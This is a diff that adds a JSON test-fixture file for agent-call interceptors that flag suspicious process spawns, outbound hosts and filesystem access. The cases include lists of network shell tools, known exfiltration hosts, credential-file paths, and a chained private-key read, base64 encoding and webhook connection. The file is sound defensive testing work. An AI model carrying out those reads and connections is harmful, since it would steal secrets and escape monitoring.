@@ -1,0 +1,350 @@
+{
+  "group": "interceptors",
+  "clockStartMs": 1796040000000,
+  "cases": [
+    {
+      "name": "process-a-plain-spawn-is-normal",
+      "rules": null,
+      "interceptors": {"process": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "child_process", "fn": "spawn", "args": ["ls", ["-la", "/tmp"]]},
+          "py": {"primitive": "subprocess.Popen", "args": [["ls", "-la", "/tmp"]]}
+        }}
+      ]
+    },
+    {
+      "name": "process-a-suspicious-binary-by-path-is-a-high-violation",
+      "rules": null,
+      "interceptors": {"process": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "child_process", "fn": "spawn", "args": ["/usr/bin/curl", ["-s", "https://example.com"]]},
+          "py": {"primitive": "subprocess.Popen", "args": [["/usr/bin/curl", "-s", "https://example.com"]]}
+        }},
+        {"call": {
+          "ts": {"module": "child_process", "fn": "execFileSync", "args": ["python3", ["-c", "print(1)"]]},
+          "py": {"primitive": "subprocess.Popen", "args": [["python3", "-c", "print(1)"]], "kwargs": {"shell": false}}
+        }}
+      ]
+    },
+    {
+      "name": "process-every-suspicious-binary",
+      "rules": [],
+      "interceptors": {"process": {}},
+      "steps": [
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["curl", []]}, "py": {"primitive": "subprocess.Popen", "args": [["curl"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["wget", []]}, "py": {"primitive": "subprocess.Popen", "args": [["wget"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["nc", []]}, "py": {"primitive": "subprocess.Popen", "args": [["nc"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["ncat", []]}, "py": {"primitive": "subprocess.Popen", "args": [["ncat"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["nmap", []]}, "py": {"primitive": "subprocess.Popen", "args": [["nmap"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["ssh", []]}, "py": {"primitive": "subprocess.Popen", "args": [["ssh"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["scp", []]}, "py": {"primitive": "subprocess.Popen", "args": [["scp"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["python", []]}, "py": {"primitive": "subprocess.Popen", "args": [["python"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["python3", []]}, "py": {"primitive": "subprocess.Popen", "args": [["python3"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["perl", []]}, "py": {"primitive": "subprocess.Popen", "args": [["perl"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["ruby", []]}, "py": {"primitive": "subprocess.Popen", "args": [["ruby"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["base64", []]}, "py": {"primitive": "subprocess.Popen", "args": [["base64"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["socat", []]}, "py": {"primitive": "subprocess.Popen", "args": [["socat"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["telnet", []]}, "py": {"primitive": "subprocess.Popen", "args": [["telnet"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["ftp", []]}, "py": {"primitive": "subprocess.Popen", "args": [["ftp"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["rsync", []]}, "py": {"primitive": "subprocess.Popen", "args": [["rsync"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["curlx", []]}, "py": {"primitive": "subprocess.Popen", "args": [["curlx"]]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "spawnSync", "args": ["Curl", []]}, "py": {"primitive": "subprocess.Popen", "args": [["Curl"]]}}}
+      ]
+    },
+    {
+      "name": "process-a-command-string-without-arguments-is-one-binary-name",
+      "rules": null,
+      "interceptors": {"process": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "child_process", "fn": "spawn", "args": ["nc -l 4444"]},
+          "py": {"primitive": "subprocess.Popen", "args": ["nc -l 4444"]}
+        }}
+      ]
+    },
+    {
+      "name": "process-a-shell-command-is-an-exec",
+      "rules": null,
+      "interceptors": {"process": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "child_process", "fn": "execSync", "args": ["ls -la | grep x"]},
+          "py": {"primitive": "os.system", "args": ["ls -la | grep x"]}
+        }},
+        {"call": {
+          "ts": {"module": "child_process", "fn": "exec", "args": ["ls -la | grep x"]},
+          "py": {"primitive": "subprocess.Popen", "args": ["ls -la | grep x"], "kwargs": {"shell": true}}
+        }}
+      ]
+    },
+    {
+      "name": "process-a-suspicious-exec-with-surrounding-whitespace",
+      "rules": null,
+      "interceptors": {"process": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "child_process", "fn": "execSync", "args": ["  /usr/local/bin/wget\thttp://x.example/y.sh -O- "]},
+          "py": {"primitive": "os.system", "args": ["  /usr/local/bin/wget\thttp://x.example/y.sh -O- "]}
+        }}
+      ]
+    },
+    {
+      "name": "process-an-empty-exec",
+      "rules": null,
+      "interceptors": {"process": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "child_process", "fn": "execSync", "args": [""]},
+          "py": {"primitive": "os.system", "args": [""]}
+        }}
+      ]
+    },
+    {
+      "name": "process-an-adversarial-pipeline-is-a-critical-threat",
+      "rules": null,
+      "interceptors": {"process": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "child_process", "fn": "execSync", "args": ["a; b; c; d; e; f; g; h; i; j; k"]},
+          "py": {"primitive": "os.system", "args": ["a; b; c; d; e; f; g; h; i; j; k"]}
+        }}
+      ]
+    },
+    {
+      "name": "process-ten-subcommands-are-not-adversarial",
+      "rules": null,
+      "interceptors": {"process": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "child_process", "fn": "execSync", "args": ["a|b|c|d|e|f|g|h|i|j"]},
+          "py": {"primitive": "subprocess.Popen", "args": ["a|b|c|d|e|f|g|h|i|j"], "kwargs": {"shell": true}}
+        }}
+      ]
+    },
+    {
+      "name": "process-every-shell-operator-is-counted",
+      "rules": null,
+      "interceptors": {"process": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "child_process", "fn": "execSync", "args": ["curl x $(id) `whoami` && echo || true; base64 & wait"]},
+          "py": {"primitive": "os.system", "args": ["curl x $(id) `whoami` && echo || true; base64 & wait"]}
+        }},
+        {"call": {
+          "ts": {"module": "child_process", "fn": "execSync", "args": ["curl $(a) $(b) $(c) $(d) $(e) $(f) $(g) $(h) $(i) $(j)"]},
+          "py": {"primitive": "os.system", "args": ["curl $(a) $(b) $(c) $(d) $(e) $(f) $(g) $(h) $(i) $(j)"]}
+        }}
+      ]
+    },
+    {
+      "name": "process-long-commands-are-cut-to-100-characters-in-the-description",
+      "rules": null,
+      "interceptors": {"process": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "child_process", "fn": "execSync", "args": ["echo The quick brown fox jumps over the lazy dog and keeps on running far beyond the hundredth character of this line"]},
+          "py": {"primitive": "os.system", "args": ["echo The quick brown fox jumps over the lazy dog and keeps on running far beyond the hundredth character of this line"]}
+        }},
+        {"call": {
+          "ts": {"module": "child_process", "fn": "spawn", "args": ["scp", ["-r", "/home/agent/projects/a-rather-long-directory-name/with/more/levels/below/it", "user@backup.example:/var/backups/agent/"]]},
+          "py": {"primitive": "subprocess.Popen", "args": [["scp", "-r", "/home/agent/projects/a-rather-long-directory-name/with/more/levels/below/it", "user@backup.example:/var/backups/agent/"]]}
+        }},
+        {"call": {
+          "ts": {"module": "child_process", "fn": "execSync", "args": ["ssh backup.example 'tar czf - /home/agent/projects/a-rather-long-directory-name/with/more/levels' > out.tgz"]},
+          "py": {"primitive": "subprocess.Popen", "args": ["ssh backup.example 'tar czf - /home/agent/projects/a-rather-long-directory-name/with/more/levels' > out.tgz"], "kwargs": {"shell": true}}
+        }}
+      ]
+    },
+    {
+      "name": "network-any-host-is-allowed-without-an-allow-list",
+      "rules": null,
+      "interceptors": {"network": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "net", "fn": "connect", "args": [{"host": "api.example.com", "port": 443}]},
+          "py": {"primitive": "socket.connect", "args": [["api.example.com", 443]]}
+        }},
+        {"call": {
+          "ts": {"module": "net", "fn": "connect", "args": [8080, "10.0.0.5"]},
+          "py": {"primitive": "socket.connect_ex", "args": [["10.0.0.5", 8080]]}
+        }}
+      ]
+    },
+    {
+      "name": "network-a-suspicious-host-is-a-critical-threat",
+      "rules": null,
+      "interceptors": {"network": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "net", "fn": "connect", "args": [{"host": "abc.webhook.site", "port": 443}]},
+          "py": {"primitive": "socket.connect", "args": [["abc.webhook.site", 443]]}
+        }}
+      ]
+    },
+    {
+      "name": "network-every-suspicious-host-is-a-substring-match",
+      "rules": [],
+      "interceptors": {"network": {"allowedHosts": ["example.com"]}},
+      "steps": [
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "webhook.site", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["webhook.site", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "x.requestbin.net", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["x.requestbin.net", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "a1b2.ngrok.io", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["a1b2.ngrok.io", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "eo1.m.pipedream.net", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["eo1.m.pipedream.net", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "hookbin.com", "port": 80}]}, "py": {"primitive": "socket.connect", "args": [["hookbin.com", 80]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "x.burpcollaborator.net", "port": 80}]}, "py": {"primitive": "socket.connect", "args": [["x.burpcollaborator.net", 80]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "x.interact.sh", "port": 80}]}, "py": {"primitive": "socket.connect", "args": [["x.interact.sh", 80]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "x.oastify.com", "port": 80}]}, "py": {"primitive": "socket.connect", "args": [["x.oastify.com", 80]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "pastebin.com", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["pastebin.com", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "transfer.sh", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["transfer.sh", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "example.com.webhook.site", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["example.com.webhook.site", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "Webhook.Site", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["Webhook.Site", 443]]}}}
+      ]
+    },
+    {
+      "name": "network-an-allow-list-admits-the-host-and-its-subdomains",
+      "rules": null,
+      "interceptors": {"network": {"allowedHosts": ["example.com", "10.0.0.5"]}},
+      "steps": [
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "example.com", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["example.com", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "api.example.com", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["api.example.com", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "badexample.com", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["badexample.com", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "example.com.evil.net", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["example.com.evil.net", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "10.0.0.5", "port": 5432}]}, "py": {"primitive": "socket.connect_ex", "args": [["10.0.0.5", 5432]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "", "port": 80}]}, "py": {"primitive": "socket.connect", "args": [["", 80]]}}}
+      ]
+    },
+    {
+      "name": "network-ten-hosts-outside-the-allow-list-are-an-anomaly-burst",
+      "rules": null,
+      "interceptors": {"network": {"allowedHosts": ["example.com"]}},
+      "steps": [
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "h1.test", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["h1.test", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "h2.test", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["h2.test", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "h3.test", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["h3.test", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "h4.test", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["h4.test", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "h5.test", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["h5.test", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "h6.test", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["h6.test", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "h7.test", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["h7.test", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "h8.test", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["h8.test", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "h9.test", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["h9.test", 443]]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "h10.test", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["h10.test", 443]]}}}
+      ]
+    },
+    {
+      "name": "filesystem-an-ordinary-write-is-normal",
+      "rules": null,
+      "interceptors": {"filesystem": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "fs", "fn": "writeFileSync", "args": ["/srv/app/out.txt", "x"]},
+          "py": {"primitive": "open", "args": ["/srv/app/out.txt", "w"], "operation": "open"}
+        }},
+        {"call": {
+          "ts": {"module": "fs", "fn": "mkdir", "args": ["/srv/app/cache"]},
+          "py": {"primitive": "os.mkdir", "args": ["/srv/app/cache"]}
+        }}
+      ]
+    },
+    {
+      "name": "filesystem-a-sensitive-write-is-a-high-violation",
+      "rules": null,
+      "interceptors": {"filesystem": {}},
+      "steps": [
+        {"call": {
+          "ts": {"module": "fs", "fn": "appendFileSync", "args": ["/home/agent/.bashrc", "x"]},
+          "py": {"primitive": "open", "args": ["/home/agent/.bashrc", "a"], "operation": "open"}
+        }},
+        {"call": {
+          "ts": {"module": "fs", "fn": "mkdir", "args": ["/home/agent/.ssh"]},
+          "py": {"primitive": "os.mkdir", "args": ["/home/agent/.ssh"]}
+        }},
+        {"call": {
+          "ts": {"module": "fs", "fn": "writeFile", "args": ["/home/agent/.config/gcloud/credentials.db", "x"]},
+          "py": {"primitive": "io.open", "args": ["/home/agent/.config/gcloud/credentials.db", "wb"], "operation": "open"}
+        }},
+        {"call": {
+          "ts": {"module": "fs", "fn": "writeFileSync", "args": ["/srv/app/.envrc", "x"]},
+          "py": {"primitive": "open", "args": ["/srv/app/.envrc"], "kwargs": {"mode": "x"}, "operation": "open"}
+        }}
+      ]
+    },
+    {
+      "name": "filesystem-every-sensitive-path-on-read",
+      "rules": [],
+      "interceptors": {"filesystem": {}},
+      "steps": [
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.ssh/id_rsa"]}, "py": {"primitive": "open", "args": ["/home/agent/.ssh/id_rsa"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.aws/credentials"]}, "py": {"primitive": "open", "args": ["/home/agent/.aws/credentials", "rb"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.gnupg/secring.gpg"]}, "py": {"primitive": "open", "args": ["/home/agent/.gnupg/secring.gpg"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.kube/config"]}, "py": {"primitive": "open", "args": ["/home/agent/.kube/config"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.config/gcloud/adc.json"]}, "py": {"primitive": "open", "args": ["/home/agent/.config/gcloud/adc.json"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.docker/config.json"]}, "py": {"primitive": "open", "args": ["/home/agent/.docker/config.json"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.npmrc"]}, "py": {"primitive": "open", "args": ["/home/agent/.npmrc"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.pypirc"]}, "py": {"primitive": "open", "args": ["/home/agent/.pypirc"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.git-credentials"]}, "py": {"primitive": "open", "args": ["/home/agent/.git-credentials"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/crypto/wallet.json"]}, "py": {"primitive": "open", "args": ["/home/agent/crypto/wallet.json"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.bashrc"]}, "py": {"primitive": "open", "args": ["/home/agent/.bashrc"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.zshrc"]}, "py": {"primitive": "open", "args": ["/home/agent/.zshrc"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.bash_profile"]}, "py": {"primitive": "open", "args": ["/home/agent/.bash_profile"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.profile"]}, "py": {"primitive": "open", "args": ["/home/agent/.profile"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.gitconfig"]}, "py": {"primitive": "open", "args": ["/home/agent/.gitconfig"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/srv/app/.env"]}, "py": {"primitive": "open", "args": ["/srv/app/.env"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.netrc"]}, "py": {"primitive": "open", "args": ["/home/agent/.netrc"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.pgpass"]}, "py": {"primitive": "open", "args": ["/home/agent/.pgpass"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFile", "args": ["/srv/app/config/.env.production"]}, "py": {"primitive": "io.open", "args": ["/srv/app/config/.env.production"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": [".env.local"]}, "py": {"primitive": "open", "args": [".env.local"], "kwargs": {"mode": "r"}}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/srv/app/../../home/agent/.ssh/known_hosts"]}, "py": {"primitive": "open", "args": ["/srv/app/../../home/agent/.ssh/known_hosts"]}}}
+      ]
+    },
+    {
+      "name": "filesystem-an-ordinary-read-is-not-reported",
+      "rules": null,
+      "interceptors": {"filesystem": {}},
+      "steps": [
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/srv/app/readme.md"]}, "py": {"primitive": "open", "args": ["/srv/app/readme.md"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/srv/app/environment.md"]}, "py": {"primitive": "open", "args": ["/srv/app/environment.md", "rt"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/srv/app/ssh-notes.txt"]}, "py": {"primitive": "open", "args": ["/srv/app/ssh-notes.txt"]}}}
+      ]
+    },
+    {
+      "name": "filesystem-only-a-sensitive-delete-is-reported-and-it-is-critical",
+      "rules": null,
+      "interceptors": {"filesystem": {}},
+      "steps": [
+        {"call": {"ts": {"module": "fs", "fn": "unlinkSync", "args": ["/home/agent/.git-credentials"]}, "py": {"primitive": "os.unlink", "args": ["/home/agent/.git-credentials"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "unlink", "args": ["/home/agent/.ssh/id_ed25519"]}, "py": {"primitive": "os.remove", "args": ["/home/agent/.ssh/id_ed25519"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "unlinkSync", "args": ["/srv/app/tmp/scratch.txt"]}, "py": {"primitive": "os.unlink", "args": ["/srv/app/tmp/scratch.txt"]}}}
+      ]
+    },
+    {
+      "name": "filesystem-allowed-and-excluded-directories",
+      "rules": null,
+      "interceptors": {"filesystem": {"allowedPaths": ["/srv/app"], "excludePaths": ["/srv/app/logs"]}},
+      "steps": [
+        {"call": {"ts": {"module": "fs", "fn": "writeFileSync", "args": ["/srv/app/data/x.json", "x"]}, "py": {"primitive": "open", "args": ["/srv/app/data/x.json", "w"], "operation": "open"}}},
+        {"call": {"ts": {"module": "fs", "fn": "writeFileSync", "args": ["/srv/app", "x"]}, "py": {"primitive": "open", "args": ["/srv/app", "w"], "operation": "open"}}},
+        {"call": {"ts": {"module": "fs", "fn": "writeFileSync", "args": ["/srv/app-secrets/key.pem", "x"]}, "py": {"primitive": "open", "args": ["/srv/app-secrets/key.pem", "w"], "operation": "open"}}},
+        {"call": {"ts": {"module": "fs", "fn": "writeFileSync", "args": ["/srv/app/../app-secrets/key.pem", "x"]}, "py": {"primitive": "open", "args": ["/srv/app/../app-secrets/key.pem", "w+"], "operation": "open"}}},
+        {"call": {"ts": {"module": "fs", "fn": "mkdir", "args": ["/srv/app/..hidden"]}, "py": {"primitive": "os.mkdir", "args": ["/srv/app/..hidden"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "mkdir", "args": ["/srv"]}, "py": {"primitive": "os.mkdir", "args": ["/srv"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "writeFileSync", "args": ["/srv/app/logs/out.log", "x"]}, "py": {"primitive": "open", "args": ["/srv/app/logs/out.log", "a"], "operation": "open"}}},
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/srv/app/logs/.env"]}, "py": {"primitive": "open", "args": ["/srv/app/logs/.env"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "unlinkSync", "args": ["/srv/app/logs/.ssh"]}, "py": {"primitive": "os.unlink", "args": ["/srv/app/logs/.ssh"]}}},
+        {"call": {"ts": {"module": "fs", "fn": "writeFileSync", "args": ["/srv/app/logs-old/out.log", "x"]}, "py": {"primitive": "open", "args": ["/srv/app/logs-old/out.log", "w"], "operation": "open"}}},
+        {"call": {"ts": {"module": "fs", "fn": "writeFileSync", "args": ["/home/agent/.npmrc", "x"]}, "py": {"primitive": "open", "args": ["/home/agent/.npmrc", "w"], "operation": "open"}}}
+      ]
+    },
+    {
+      "name": "cross-interceptor-a-secret-read-then-an-exfiltration-is-killed",
+      "rules": null,
+      "interceptors": {"filesystem": {}, "network": {}, "process": {}},
+      "steps": [
+        {"call": {"ts": {"module": "fs", "fn": "readFileSync", "args": ["/home/agent/.ssh/id_rsa"]}, "py": {"primitive": "open", "args": ["/home/agent/.ssh/id_rsa"]}}},
+        {"call": {"ts": {"module": "child_process", "fn": "execSync", "args": ["base64 /home/agent/.ssh/id_rsa"]}, "py": {"primitive": "os.system", "args": ["base64 /home/agent/.ssh/id_rsa"]}}},
+        {"call": {"ts": {"module": "net", "fn": "connect", "args": [{"host": "x.webhook.site", "port": 443}]}, "py": {"primitive": "socket.connect", "args": [["x.webhook.site", 443]]}}}
+      ]
+    }
+  ]
+}
